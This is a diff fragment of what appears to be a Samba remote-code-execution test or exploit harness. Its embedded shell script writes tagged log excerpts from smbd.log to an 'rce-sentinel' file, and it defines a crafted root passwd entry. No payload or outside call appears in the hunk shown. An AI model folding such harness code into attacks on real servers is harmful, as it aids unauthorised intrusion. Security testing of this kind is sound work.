@@ -919,7 +919,9 @@ printf 'P6G ' >> /scratch/rce-sentinel
 # sesssetup classifier lines (Got anonymous request / Domain= / name=)
 # are the verdict - one line, bounded to the 128-byte view
 printf 'P6J ' >> /scratch/rce-sentinel
-tail -c 20 /scratch/smbd.log 2>/dev/null >> /scratch/rce-sentinel
+# the looked-up service name as RAW OCTAL (the 'ip' artifacts survived
+# cat -v; render the bytes exactly)
+grep "couldn.t find service" /scratch/smbd.log 2>/dev/null | tail -1 | tr '\n' ']' | tail -c 70 | od -c | head -4 | tr '\n' '|' | cut -c1-42 >> /scratch/rce-sentinel
 sleep 60
 """
 P6_PASSWD = (b"root:x:0:0:root:/root:/bin/false\n"
